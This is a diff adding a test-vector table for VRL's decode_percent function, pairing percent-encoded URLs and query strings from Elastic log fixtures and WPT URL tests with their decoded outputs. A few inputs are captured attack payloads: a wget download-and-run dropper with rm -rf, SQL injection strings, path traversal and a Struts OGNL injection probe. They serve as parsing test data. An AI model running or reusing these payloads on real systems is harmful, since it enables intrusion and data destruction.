@@ -1,0 +1,173 @@
+# VRL 0.35.0 decode_percent, used on url.path in the filebeat program: percent_encoding's decode, U+FFFD for bytes that aren't UTF-8.
+# Columns: input, the consumer's output, source of the input, status (same: grippo agrees, gap: it doesn't).
+# Cells escape tab, newline, carriage return and backslash. Outputs come from running the consumer's code over the input. A source of edge is a hand-written case.
+input	output	source	status	grippo
+/A%20Beka%20G1%20Howe/029_AND_30/15%20reading%20elephants.mp4	/A Beka G1 Howe/029_AND_30/15 reading elephants.mp4	elastic-compat:apache/access/test-access-basic/expected.ndjson	same	
+cmd=getxicoreajax&amp;opts=%7B%22func%22%3A%22get_admin_tasks_html%22%2C%22args%22%3A%22%22%7D&amp;nsp=b5c7d5d4b6f7d0cf0c92f9cbdf737f6a5c838218425e6ae21	cmd=getxicoreajax&amp;opts={"func":"get_admin_tasks_html","args":""}&amp;nsp=b5c7d5d4b6f7d0cf0c92f9cbdf737f6a5c838218425e6ae21	elastic-compat:apache/access/test-access-ssl-request/expected.ndjson	same	
+cmd=getxicoreajax&opts=%7B%22func%22%3A%22get_pagetop_alert_content_html%22%2C%22args%22%3A%22%22%7D&nsp=c2700eab9797eda8a9f65a3ab17a6adbceccd60a6cca7708650a5923950d	cmd=getxicoreajax&opts={"func":"get_pagetop_alert_content_html","args":""}&nsp=c2700eab9797eda8a9f65a3ab17a6adbceccd60a6cca7708650a5923950d	elastic-compat:apache/access/test-access-ssl-request/expected.ndjson	same	
+http://ocsp.entrust.net/MFEwTzBNMEswSTAJBgUrDgMCGgUABBRr2bwARTxMtEy9aspRAZg5QFhagQQUgrrWPZfOn89x6JI3r%2F2ztWk1V88CEHHvVXSvNVTDWixp9m9La80%3D	http://ocsp.entrust.net/MFEwTzBNMEswSTAJBgUrDgMCGgUABBRr2bwARTxMtEy9aspRAZg5QFhagQQUgrrWPZfOn89x6JI3r/2ztWk1V88CEHHvVXSvNVTDWixp9m9La80=	elastic-compat:arista_ngfw/log/test-http-response/expected.ndjson	same	
+P1=1685040131&P2=404&P3=2&P4=Vf%2fpxph%2fQJH7%2bPZqc3Xz67gngLpb9rnmPKNOcGPYlicP6iPXjtm%2fbGOxnQU8ZrFgGnsw8Ipj14OS%2fVkJglNd6A%3d%3d	P1=1685040131&P2=404&P3=2&P4=Vf/pxph/QJH7+PZqc3Xz67gngLpb9rnmPKNOcGPYlicP6iPXjtm/bGOxnQU8ZrFgGnsw8Ipj14OS/VkJglNd6A==	elastic-compat:arista_ngfw/log/test-http-response/expected.ndjson	same	
+P1=1685039689&P2=404&P3=2&P4=J5KXMJWKulWN6iU7zXXnBHsN5grFqq4jTLeBolgTSTDCAvNAorpE%2fWRUlfYgNfcHUzyzDSl9S5jMYOK%2fY9Gqjg%3d%3d	P1=1685039689&P2=404&P3=2&P4=J5KXMJWKulWN6iU7zXXnBHsN5grFqq4jTLeBolgTSTDCAvNAorpE/WRUlfYgNfcHUzyzDSl9S5jMYOK/Y9Gqjg==	elastic-compat:arista_ngfw/log/test-http-response/expected.ndjson	same	
+http://ocsp.verisign.com/MFEwTzBNMEswSTAJBgUrDgMCGgUABBTSqZMG5M8TA9rdzkbCnNwuMAd5VgQUz5mp6nsm9EvJjo%2FX8AUm7%2BPSp50CECnEX2U8xxBTGE6%2BVZZgJjI%3D	http://ocsp.verisign.com/MFEwTzBNMEswSTAJBgUrDgMCGgUABBTSqZMG5M8TA9rdzkbCnNwuMAd5VgQUz5mp6nsm9EvJjo/X8AUm7+PSp50CECnEX2U8xxBTGE6+VZZgJjI=	elastic-compat:arista_ngfw/log/test-http-response/expected.ndjson	same	
+cd+/tmp;rm+-rf+*;wget+ a.tigoinari.tk/jaws;sh+/tmp/jaws	cd+/tmp;rm+-rf+*;wget+ a.tigoinari.tk/jaws;sh+/tmp/jaws	elastic-compat:aws/elb_logs/test-alb/expected.ndjson	same	
+$select=displayName,id,deviceId\\u0026$search=%22displayName:a%22\\u0026$top=30	$select=displayName,id,deviceId\\u0026$search="displayName:a"\\u0026$top=30	elastic-compat:azure/graphactivitylogs/test-activitylogs-raw/expected.ndjson	same	
+fields=metadata,kind,spec.profile&filter=kind%3Dgroup%2Crelations.hasMember%3Duser%3Adefault%2Fguest	fields=metadata,kind,spec.profile&filter=kind=group,relations.hasMember=user:default/guest	elastic-compat:backstage/logs/test-audit/expected.ndjson	same	
+facet=metadata.namespace&filter=kind%3Dcomponent	facet=metadata.namespace&filter=kind=component	elastic-compat:backstage/logs/test-audit/expected.ndjson	same	
+facet=metadata.tags&filter=kind%3Dcomponent	facet=metadata.tags&filter=kind=component	elastic-compat:backstage/logs/test-audit/expected.ndjson	same	
+filter=kind%3DResource%2Cspec.type%3Dgithub-repository%2Cspec.implementation.apiVersion%3Dgithub.example.com%2Fv1	filter=kind=Resource,spec.type=github-repository,spec.implementation.apiVersion=github.example.com/v1	elastic-compat:backstage/logs/test-audit/expected.ndjson	same	
+filter=kind%3DNothingOfThisKind	filter=kind=NothingOfThisKind	elastic-compat:backstage/logs/test-audit/expected.ndjson	same	
+filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-001&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-002&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-003&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-004&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-005&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-006&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-007&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-008&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-009&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-010&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-011&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-012&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-013&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-014&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-015&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-016&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-017&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-018&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-019&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-020&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-021&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-022&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-023&filter=kind%3DComponent%2Cmetadata.name%3Dcomponent-024	filter=kind=Component,metadata.name=component-001&filter=kind=Component,metadata.name=component-002&filter=kind=Component,metadata.name=component-003&filter=kind=Component,metadata.name=component-004&filter=kind=Component,metadata.name=component-005&filter=kind=Component,metadata.name=component-006&filter=kind=Component,metadata.name=component-007&filter=kind=Component,metadata.name=component-008&filter=kind=Component,metadata.name=component-009&filter=kind=Component,metadata.name=component-010&filter=kind=Component,metadata.name=component-011&filter=kind=Component,metadata.name=component-012&filter=kind=Component,metadata.name=component-013&filter=kind=Component,metadata.name=component-014&filter=kind=Component,metadata.name=component-015&filter=kind=Component,metadata.name=component-016&filter=kind=Component,metadata.name=component-017&filter=kind=Component,metadata.name=component-018&filter=kind=Component,metadata.name=component-019&filter=kind=Component,metadata.name=component-020&filter=kind=Component,metadata.name=component-021&filter=kind=Component,metadata.name=component-022&filter=kind=Component,metadata.name=component-023&filter=kind=Component,metadata.name=component-024	elastic-compat:backstage/logs/test-backstage-logs-long-url-sample/expected.ndjson	same	
+CurrentVersion=0.219.0&PartnerID=4047&Name=UpdatedApp&Value=1&UserName=OW_ffffffff-0052-4e41-bd2c-0511667dd4aa&Extra=%255b%257b%2522Name%2522%253a%2522Name%2522%252c%2522Value%2522%253a%2522oldfhfbggeglgjgenidckaneodejpjkaggklojma%2522%257d%252c%257b%2522Name%2522%253a%2522Version%2522%252c%2522Value%2522%253a%2522221.0.3%2522%257d%252c%257b%2522Name%2522%253a%2522app_channel%2522%252c%2522Value%2522%253a%2522%2522%257d%255d&owver=0.219.0.3&MUID=be987755-daa3-4cd7-b14c-7eee43920149	CurrentVersion=0.219.0&PartnerID=4047&Name=UpdatedApp&Value=1&UserName=OW_ffffffff-0052-4e41-bd2c-0511667dd4aa&Extra=%5b%7b%22Name%22%3a%22Name%22%2c%22Value%22%3a%22oldfhfbggeglgjgenidckaneodejpjkaggklojma%22%7d%2c%7b%22Name%22%3a%22Version%22%2c%22Value%22%3a%22221.0.3%22%7d%2c%7b%22Name%22%3a%22app_channel%22%2c%22Value%22%3a%22%22%7d%5d&owver=0.219.0.3&MUID=be987755-daa3-4cd7-b14c-7eee43920149	elastic-compat:cisco_umbrella/log/test-umbrella-proxylogs/expected.ndjson	same	
+CurrentVersion=0.219.0&PartnerID=4047&Name=ConnectedUser&Value=1&UserName=OW_ffffffff-0052-4e41-bd2c-0511667dd4aa&Extra=%255b%257b%2522Name%2522%253a%2522OWChannel%2522%252c%2522Value%2522%253a%2522Regular%2522%257d%252c%257b%2522Name%2522%253a%2522OWVersion%2522%252c%2522Value%2522%253a%25220.219.0.3%2522%257d%252c%257b%2522Name%2522%253a%2522InstalledApps%2522%252c%2522Value%2522%253a%2522%255b%255c%2522cchhcaiapeikjbdbpfplgmpobbcdkdaphclbmkbj%255c%2522%255d%2522%257d%252c%257b%2522Name%2522%253a%2522LoggedIn%2522%252c%2522Value%2522%253a%2522False%2522%257d%252c%257b%2522Name%2522%253a%2522GIds%2522%252c%2522Value%2522%253a%2522%255b10746%252c10778%252c10798%252c21216%252c21344%252c21652%252c21784%252c21794%252c4688%252c6365%252c7764%252c8032%255d%2522%257d%255d&owver=0.219.0.3&MUID=be987755-daa3-4cd7-b14c-7eee43920149	CurrentVersion=0.219.0&PartnerID=4047&Name=ConnectedUser&Value=1&UserName=OW_ffffffff-0052-4e41-bd2c-0511667dd4aa&Extra=%5b%7b%22Name%22%3a%22OWChannel%22%2c%22Value%22%3a%22Regular%22%7d%2c%7b%22Name%22%3a%22OWVersion%22%2c%22Value%22%3a%220.219.0.3%22%7d%2c%7b%22Name%22%3a%22InstalledApps%22%2c%22Value%22%3a%22%5b%5c%22cchhcaiapeikjbdbpfplgmpobbcdkdaphclbmkbj%5c%22%5d%22%7d%2c%7b%22Name%22%3a%22LoggedIn%22%2c%22Value%22%3a%22False%22%7d%2c%7b%22Name%22%3a%22GIds%22%2c%22Value%22%3a%22%5b10746%2c10778%2c10798%2c21216%2c21344%2c21652%2c21784%2c21794%2c4688%2c6365%2c7764%2c8032%5d%22%7d%5d&owver=0.219.0.3&MUID=be987755-daa3-4cd7-b14c-7eee43920149	elastic-compat:cisco_umbrella/log/test-umbrella-proxylogs/expected.ndjson	same	
+CurrentVersion=0.219.0&PartnerID=4047&Name=overwolf_init&Value=1&UserName=OW_ffffffff-0052-4e41-bd2c-0511667dd4aa&Extra=%255b%257b%2522Name%2522%253a%2522origin%2522%252c%2522Value%2522%253a%2522silent%2522%257d%255d&owver=0.219.0.3&MUID=be987755-daa3-4cd7-b14c-7eee43920149	CurrentVersion=0.219.0&PartnerID=4047&Name=overwolf_init&Value=1&UserName=OW_ffffffff-0052-4e41-bd2c-0511667dd4aa&Extra=%5b%7b%22Name%22%3a%22origin%22%2c%22Value%22%3a%22silent%22%7d%5d&owver=0.219.0.3&MUID=be987755-daa3-4cd7-b14c-7eee43920149	elastic-compat:cisco_umbrella/log/test-umbrella-proxylogs/expected.ndjson	same	
+filter_path=errors%2Citems.%2A.error%2Citems.%2A.status	filter_path=errors,items.*.error,items.*.status	elastic-compat:citrix_adc/log/test-citrix-rfc5424/expected.ndjson	same	
+login_name=abc&passwd=123456789234&drinking_pref=on&text_area=&loginButton=ClickToLogin&as_sfid=AAAAAAWIahZuYoIFbjBhYMP05mJLTwEfIY0a7AKGMg3jIBaKmwtK4t7M7lNxOgj7Gmd3SZc8KUj6CR6a7W5kIWDRHN8PtK1Zc-txHkHNx1WknuG9DzTuM7t1THhluevXu9I4kp8%3D&as_fid=feeec8758b41740eedeeb6b35b85dfd3d5def30c	login_name=abc&passwd=123456789234&drinking_pref=on&text_area=&loginButton=ClickToLogin&as_sfid=AAAAAAWIahZuYoIFbjBhYMP05mJLTwEfIY0a7AKGMg3jIBaKmwtK4t7M7lNxOgj7Gmd3SZc8KUj6CR6a7W5kIWDRHN8PtK1Zc-txHkHNx1WknuG9DzTuM7t1THhluevXu9I4kp8=&as_fid=feeec8758b41740eedeeb6b35b85dfd3d5def30c	elastic-compat:citrix_adc/log/test-citrix-waf-cef/expected.ndjson	same	
+Cmd\\=Ping&User\\=username%40domainname&DeviceId\\=FEDCBA9876543210FEDCBA9876543210&DeviceType\\=iPhone	Cmd\\=Ping&User\\=username@domainname&DeviceId\\=FEDCBA9876543210FEDCBA9876543210&DeviceType\\=iPhone	elastic-compat:citrix_waf/log/test-citrix-waf-rfc5424/expected.ndjson	same	
+http://host.westus.cloudapp.azure.com/admin/..%2F..%2F..%2Fdirectory/file	http://host.westus.cloudapp.azure.com/admin/../../../directory/file	elastic-compat:f5_bigip/log/test-pipeline-bigip-asm/expected.ndjson	same	
+family=Roboto:300,400,500,700|Google+Sans:400,500,700|Google+Sans+Text:400,500,700&lang=de	family=Roboto:300,400,500,700|Google+Sans:400,500,700|Google+Sans+Text:400,500,700&lang=de	elastic-compat:fortinet_fortiproxy/log/test-example/expected.ndjson	same	
+/rest/v1/system/subsystems/management_module/1%2F1	/rest/v1/system/subsystems/management_module/1/1	elastic-compat:hpe_aruba_cx/log/test-aruba-cx/expected.ndjson	same	
+https://www.domain.com/sites/default/files/files/Health/B-%20Standard%20Solicitation%20Provisions%20and%20Instructions.pdf	https://www.domain.com/sites/default/files/files/Health/B- Standard Solicitation Provisions and Instructions.pdf	elastic-compat:imperva_cloud_waf/event/test-event/expected.ndjson	same	
+id=3%20or%20%27a%27=%27a%27	id=3 or 'a'='a'	elastic-compat:modsecurity/auditlog/test-apache-audit/expected.ndjson	same	
+id=%27+OR+1%3D%271&Submit=Submit	id='+OR+1='1&Submit=Submit	elastic-compat:modsecurity/auditlog/test-apache-audit/expected.ndjson	same	
+address=delhi+technological+university	address=delhi+technological+university	elastic-compat:nginx_ingress_controller/access/test-ingest-raw/expected.ndjson	same	
+https://testsiem2-my.sharepoint.com/personal/asr_testsiem2_onmicrosoft_com/Documents/Customers%20Financial%20Data.docx	https://testsiem2-my.sharepoint.com/personal/asr_testsiem2_onmicrosoft_com/Documents/Customers Financial Data.docx	elastic-compat:o365/audit/11-dlp-sharepoint/expected.ndjson	same	
+https://testsiem2-my.sharepoint.com/personal/asr_testsiem2_onmicrosoft_com/Documents/Customers%20Financial%20Data%20Copy.docx	https://testsiem2-my.sharepoint.com/personal/asr_testsiem2_onmicrosoft_com/Documents/Customers Financial Data Copy.docx	elastic-compat:o365/audit/11-dlp-sharepoint/expected.ndjson	same	
+https://testsiem2-my.sharepoint.com/personal/asr_testsiem2_onmicrosoft_com/Documents/INTERNAL%20CREDIT%20CARD%20NUMBERS.docx	https://testsiem2-my.sharepoint.com/personal/asr_testsiem2_onmicrosoft_com/Documents/INTERNAL CREDIT CARD NUMBERS.docx	elastic-compat:o365/audit/11-dlp-sharepoint/expected.ndjson	same	
+https://testsiem2.sharepoint.com/sites/Internalcommunications/Shared%20Documents/Document.docx	https://testsiem2.sharepoint.com/sites/Internalcommunications/Shared Documents/Document.docx	elastic-compat:o365/audit/11-dlp-sharepoint/expected.ndjson	same	
+cb=1481065476497&pet=preroll&pageUrl=http%3A%2F%2Fbbc.com%2F&eov=eov&a.cluster=0&a.pvt=0&width=300&height=250&a.sdk=adaptv&a.sdkType=js&a.d.pageUrl=http%3A%2F%2Fwww.bbc.com%2Fsport&referrerUrl=http%3A%2F%2Fwww.bbc.com%2Fearth%2Fworld&depth=0&p.vw.active=-1&p.vw.area=-1&p.vw.domId=-1&p.vw.framerate=-1&p.vw.geometric=-1&p.vw.pHeight=0&p.vw.psize=-1&p.vw.pWidth=0&p.vw.viewable=-1&p.vw.viewableOpportunity=-1	cb=1481065476497&pet=preroll&pageUrl=http://bbc.com/&eov=eov&a.cluster=0&a.pvt=0&width=300&height=250&a.sdk=adaptv&a.sdkType=js&a.d.pageUrl=http://www.bbc.com/sport&referrerUrl=http://www.bbc.com/earth/world&depth=0&p.vw.active=-1&p.vw.area=-1&p.vw.domId=-1&p.vw.framerate=-1&p.vw.geometric=-1&p.vw.pHeight=0&p.vw.psize=-1&p.vw.pWidth=0&p.vw.viewable=-1&p.vw.viewableOpportunity=-1	elastic-compat:sophos/xg/test-sophos-18-5-content-filtering-http/expected.ndjson	same	
+type=myWanIpAddressGet&bodyId=tsn%3A846001190AE52F2	type=myWanIpAddressGet&bodyId=tsn:846001190AE52F2	elastic-compat:sophos/xg/test-xg-cfilter-new/expected.ndjson	same	
+server04.example.com//${%23w%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse').getWriter(),%23w.print('Nessus%20Response:%20'),%23w.println('struts_2_3_14_3_command_execution-1365356639'),%23w.flush(),%23w.close()}.action	server04.example.com//${#w=#context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse').getWriter(),#w.print('Nessus Response: '),#w.println('struts_2_3_14_3_command_execution-1365356639'),#w.flush(),#w.close()}.action	elastic-compat:symantec_endpoint/log/test-agent-security/expected.ndjson	same	
+continuation-token=QqXH4lGCYfoJVu%2BLEm2ACCbFcwoVjpIq%2B2JaWGSNcQ4TpbDGFDaGFWXLumcq0C%2FlIq9czQiWjJgtKczpwyuvxek4tKyLCRevyYiCUMO5HbWqa2WVLTSY&list-type=2&prefix=audit%2Fauditlog%2F2025%2F1 HTTP/1.1	continuation-token=QqXH4lGCYfoJVu+LEm2ACCbFcwoVjpIq+2JaWGSNcQ4TpbDGFDaGFWXLumcq0C/lIq9czQiWjJgtKczpwyuvxek4tKyLCRevyYiCUMO5HbWqa2WVLTSY&list-type=2&prefix=audit/auditlog/2025/1 HTTP/1.1	elastic-compat:tencent_cloud/cos/test-cos-log/expected.ndjson	same	
+continuation-token=QqXH4lGCYfoJVu%2BLEm2ACCbFcwoVjpIt%2B2JaWGSCcQ4uPPnGdFhgAAUNk8VSjJE0INOPrZXBPEYW2eUGfMaTAh5PjDBxuxLtqxK5h1UN09LHvQ7SENqq&list-type=2&prefix=audit%2Fauditlog%2F2025%2F1 HTTP/1.1	continuation-token=QqXH4lGCYfoJVu+LEm2ACCbFcwoVjpIt+2JaWGSCcQ4uPPnGdFhgAAUNk8VSjJE0INOPrZXBPEYW2eUGfMaTAh5PjDBxuxLtqxK5h1UN09LHvQ7SENqq&list-type=2&prefix=audit/auditlog/2025/1 HTTP/1.1	elastic-compat:tencent_cloud/cos/test-cos-log/expected.ndjson	same	
+list-type=2&prefix=audit%2Fauditlog%2F2025%2F1 HTTP/1.1	list-type=2&prefix=audit/auditlog/2025/1 HTTP/1.1	elastic-compat:tencent_cloud/cos/test-cos-log/expected.ndjson	same	
+continuation-token=QqXH4lGCYfoJVu%2BLEm2ACCbFcwoVjpAp%2B2JaWGqJcweIB9%2FW0c%2BviZ81XpAOqPkQU8oSini8vcVccgUmggggNokXYm4XJ5LIQ%2BYk3zcavGKZNZtuBFnV&list-type=2&prefix=audit%2Fauditlog%2F2025%2F1 HTTP/1.1	continuation-token=QqXH4lGCYfoJVu+LEm2ACCbFcwoVjpAp+2JaWGqJcweIB9/W0c+viZ81XpAOqPkQU8oSini8vcVccgUmggggNokXYm4XJ5LIQ+Yk3zcavGKZNZtuBFnV&list-type=2&prefix=audit/auditlog/2025/1 HTTP/1.1	elastic-compat:tencent_cloud/cos/test-cos-log/expected.ndjson	same	
+continuation-token=QqXH4lGCYfoJVu%2BLEm2ACCbFcwoVjpIh%2B2JaWGWJcQ6bWfBT5svOwgL6JlSyhnKcxvBZntIQ6TfhYl7gUEZXo4bLhFEkjCixgBLDaGurzrN249fOa96w&list-type=2&prefix=audit%2Fauditlog%2F2025%2F1 HTTP/1.1	continuation-token=QqXH4lGCYfoJVu+LEm2ACCbFcwoVjpIh+2JaWGWJcQ6bWfBT5svOwgL6JlSyhnKcxvBZntIQ6TfhYl7gUEZXo4bLhFEkjCixgBLDaGurzrN249fOa96w&list-type=2&prefix=audit/auditlog/2025/1 HTTP/1.1	elastic-compat:tencent_cloud/cos/test-cos-log/expected.ndjson	same	
+https://example.appspot.com/2/https%40securelogin-example.bp.poste.it	https://example.appspot.com/2/https@securelogin-example.bp.poste.it	elastic-compat:ti_anomali/threatstream/test-anomali-threatstream/expected.ndjson	same	
+example.net/%e3%83%9d%e3%82%b1%e3%83%a2%e3%83%b3-%e3%82%bb%e3%83%b3%e3%82%bf%e3%83%bc-%e6%a8%aa%e6%b5%9c-%e7%a7%bb%e8%bb%a2-%e3%81%aa%e3%81%9c/%e3%81%b5%e3%82%8b%e3%81%95%e3%81%a8-%e7%b4%8d%e7%a8%8e-%e3%83%88%e3%82%a4%e3%83%ac%e3%83%83%e3%83%88-%e3%83%9a%e3%83%bc%e3%83%91%e3%83%bc-%e9%82%84%e5%85%83-%e7%8e%87/%e6%9c%9d%e6%97%a5-%e6%96%b0%e8%81%9e-be-%e3%83%91%e3%82%ba%e3%83%a	example.net/ポケモン-センター-横浜-移転-なぜ/ふるさと-納税-トイレット-ペーパー-還元-率/朝日-新聞-be-パズ�%a	elastic-compat:ti_recordedfuture/threat/test-url-default/expected.ndjson	same	
+/ocsp04-aaica02/ME4wTKADAgEAMEUwQzBBMAkGBSsOAwIaBQAEFNqvF+Za6oA4ceFRLsAWwEInjUhJBBQx6napI3Sl39T97qDBpp7GEQ4R7AIIUP1IOZZ86ns=	/ocsp04-aaica02/ME4wTKADAgEAMEUwQzBBMAkGBSsOAwIaBQAEFNqvF+Za6oA4ceFRLsAWwEInjUhJBBQx6napI3Sl39T97qDBpp7GEQ4R7AIIUP1IOZZ86ns=	elastic-compat:zeek/http/test-http/expected.ndjson	same	
+http://msedge.b.tlu.di.delivery.mp.microsoft.com/filestreamingservice/ocsp04-aaica02/ME4wTKADAgEAMEUwQzBBMAkGBSsOAwIaBQAEFNqvF+Za6oA4ceFRLsAWwEInjUhJBBQx6napI3Sl39T97qDBpp7GEQ4R7AIIUP1IOZZ86ns=	http://msedge.b.tlu.di.delivery.mp.microsoft.com/filestreamingservice/ocsp04-aaica02/ME4wTKADAgEAMEUwQzBBMAkGBSsOAwIaBQAEFNqvF+Za6oA4ceFRLsAWwEInjUhJBBQx6napI3Sl39T97qDBpp7GEQ4R7AIIUP1IOZZ86ns=	elastic-compat:zeek/http/test-http/expected.ndjson	same	
+file://example%/	file://example%/	wpt-url:urltestdata.json#87	same	
+http://example.com/foo/%2e	http://example.com/foo/.	wpt-url:urltestdata.json#153	same	
+http://example.com/foo/%2e%2	http://example.com/foo/.%2	wpt-url:urltestdata.json#154	same	
+http://example.com/foo/%2e./%2e%2e/.%2e/%2e.bar	http://example.com/foo/../../../..bar	wpt-url:urltestdata.json#155	same	
+http://example.com/%20foo	http://example.com/ foo	wpt-url:urltestdata.json#160	same	
+http://example.com/foo%	http://example.com/foo%	wpt-url:urltestdata.json#161	same	
+http://example.com/foo%2	http://example.com/foo%2	wpt-url:urltestdata.json#162	same	
+http://example.com/foo%2zbar	http://example.com/foo%2zbar	wpt-url:urltestdata.json#163	same	
+http://example.com/foo%2Â©zbar	http://example.com/foo%2Â©zbar	wpt-url:urltestdata.json#164	same	
+http://example.com/foo%41%7a	http://example.com/fooAz	wpt-url:urltestdata.json#165	same	
+http://example.com/foo\t%91	http://example.com/foo\t�	wpt-url:urltestdata.json#166	same	
+http://example.com/foo%00%51	http://example.com/foo Q	wpt-url:urltestdata.json#167	same	
+http://example.com/(%28:%3A%29)	http://example.com/((::))	wpt-url:urltestdata.json#168	same	
+http://example.com/%3A%3a%3C%3c	http://example.com/::<<	wpt-url:urltestdata.json#169	same	
+http://example.com/@asdf%40	http://example.com/@asdf@	wpt-url:urltestdata.json#173	same	
+http://www/foo%2Ehtml	http://www/foo.html	wpt-url:urltestdata.json#184	same	
+http://www/foo/%2E/html	http://www/foo/./html	wpt-url:urltestdata.json#185	same	
+http://%25DOMAIN:foobar@foodomain.com/	http://%DOMAIN:foobar@foodomain.com/	wpt-url:urltestdata.json#187	same	
+https://example.com/aaa/bbb/%2e%2e	https://example.com/aaa/bbb/..	wpt-url:urltestdata.json#230	same	
+https://%EF%BF%BD	https://�	wpt-url:urltestdata.json#317	same	
+sc://%/	sc://%/	wpt-url:urltestdata.json#437	same	
+wow:%NBD	wow:%NBD	wpt-url:urltestdata.json#448	same	
+wow:%1G	wow:%1G	wpt-url:urltestdata.json#449	same	
+http://a%b/	http://a%b/	wpt-url:urltestdata.json#497	same	
+http://ho%00st/	http://ho st/	wpt-url:urltestdata.json#510	same	
+http://ho%01st/	http://host/	wpt-url:urltestdata.json#511	same	
+http://ho%02st/	http://host/	wpt-url:urltestdata.json#512	same	
+http://ho%03st/	http://host/	wpt-url:urltestdata.json#513	same	
+http://ho%04st/	http://host/	wpt-url:urltestdata.json#514	same	
+http://ho%05st/	http://host/	wpt-url:urltestdata.json#515	same	
+http://ho%06st/	http://host/	wpt-url:urltestdata.json#516	same	
+http://ho%07st/	http://host/	wpt-url:urltestdata.json#517	same	
+http://ho%08st/	http://host/	wpt-url:urltestdata.json#518	same	
+http://ho%09st/	http://ho\tst/	wpt-url:urltestdata.json#519	same	
+http://ho%0Ast/	http://ho\nst/	wpt-url:urltestdata.json#520	same	
+http://ho%0Bst/	http://host/	wpt-url:urltestdata.json#521	same	
+http://ho%0Cst/	http://host/	wpt-url:urltestdata.json#522	same	
+http://ho%0Dst/	http://ho\rst/	wpt-url:urltestdata.json#523	same	
+http://ho%0Est/	http://host/	wpt-url:urltestdata.json#524	same	
+http://ho%0Fst/	http://host/	wpt-url:urltestdata.json#525	same	
+http://ho%10st/	http://host/	wpt-url:urltestdata.json#526	same	
+http://ho%11st/	http://host/	wpt-url:urltestdata.json#527	same	
+http://ho%12st/	http://host/	wpt-url:urltestdata.json#528	same	
+http://ho%13st/	http://host/	wpt-url:urltestdata.json#529	same	
+http://ho%14st/	http://host/	wpt-url:urltestdata.json#530	same	
+http://ho%15st/	http://host/	wpt-url:urltestdata.json#531	same	
+http://ho%16st/	http://host/	wpt-url:urltestdata.json#532	same	
+http://ho%17st/	http://host/	wpt-url:urltestdata.json#533	same	
+http://ho%18st/	http://host/	wpt-url:urltestdata.json#534	same	
+http://ho%19st/	http://host/	wpt-url:urltestdata.json#535	same	
+http://ho%1Ast/	http://host/	wpt-url:urltestdata.json#536	same	
+http://ho%1Bst/	http://host/	wpt-url:urltestdata.json#537	same	
+http://ho%1Cst/	http://host/	wpt-url:urltestdata.json#538	same	
+http://ho%1Dst/	http://host/	wpt-url:urltestdata.json#539	same	
+http://ho%1Est/	http://host/	wpt-url:urltestdata.json#540	same	
+http://ho%1Fst/	http://host/	wpt-url:urltestdata.json#541	same	
+http://ho%20st/	http://ho st/	wpt-url:urltestdata.json#542	same	
+http://ho%23st/	http://ho#st/	wpt-url:urltestdata.json#543	same	
+http://ho%25st/	http://ho%st/	wpt-url:urltestdata.json#544	same	
+http://ho%2Fst/	http://ho/st/	wpt-url:urltestdata.json#545	same	
+http://ho%3Ast/	http://ho:st/	wpt-url:urltestdata.json#546	same	
+http://ho%3Cst/	http://ho<st/	wpt-url:urltestdata.json#547	same	
+http://ho%3Est/	http://ho>st/	wpt-url:urltestdata.json#548	same	
+http://ho%3Fst/	http://ho?st/	wpt-url:urltestdata.json#549	same	
+http://ho%40st/	http://ho@st/	wpt-url:urltestdata.json#550	same	
+http://ho%5Bst/	http://ho[st/	wpt-url:urltestdata.json#551	same	
+http://ho%5Cst/	http://ho\\st/	wpt-url:urltestdata.json#552	same	
+http://ho%5Dst/	http://ho]st/	wpt-url:urltestdata.json#553	same	
+http://ho%7Cst/	http://ho|st/	wpt-url:urltestdata.json#554	same	
+http://!"$&'()*+,-.;=_`{}~/	http://!"$&'()*+,-.;=_`{}~/	wpt-url:urltestdata.json#557	same	
+ftp://example.com%80/	ftp://example.com�/	wpt-url:urltestdata.json#560	same	
+ftp://example.com%A0/	ftp://example.com�/	wpt-url:urltestdata.json#561	same	
+https://example.com%80/	https://example.com�/	wpt-url:urltestdata.json#562	same	
+https://example.com%A0/	https://example.com�/	wpt-url:urltestdata.json#563	same	
+ftp://%e2%98%83	ftp://☃	wpt-url:urltestdata.json#564	same	
+https://%e2%98%83	https://☃	wpt-url:urltestdata.json#565	same	
+foo=%7B%22abc%22	foo={"abc"	wpt-url:urltestdata.json#568	same	
+file:///C%3A/	file:///C:/	wpt-url:urltestdata.json#613	same	
+file:///C%7C/	file:///C|/	wpt-url:urltestdata.json#614	same	
+file://%43%3A	file://C:	wpt-url:urltestdata.json#615	same	
+file://%43%7C	file://C|	wpt-url:urltestdata.json#616	same	
+file://%43|	file://C|	wpt-url:urltestdata.json#617	same	
+file://C%7C	file://C|	wpt-url:urltestdata.json#618	same	
+file://%43%7C/	file://C|/	wpt-url:urltestdata.json#619	same	
+https://%43%7C/	https://C|/	wpt-url:urltestdata.json#620	same	
+asdf://%43|/	asdf://C|/	wpt-url:urltestdata.json#621	same	
+asdf://%43%7C/	asdf://C|/	wpt-url:urltestdata.json#622	same	
+git+https://github.com/foo/bar	git+https://github.com/foo/bar	wpt-url:urltestdata.json#766	same	
+non-special://%E2%80%A0/	non-special://†/	wpt-url:urltestdata.json#785	same	
+non-special://H%4fSt/path	non-special://HOSt/path	wpt-url:urltestdata.json#786	same	
+blob:http%3a//example.org/	blob:http://example.org/	wpt-url:urltestdata.json#806	same	
+%23%23	##	wpt-url:urltestdata.json#821	same	
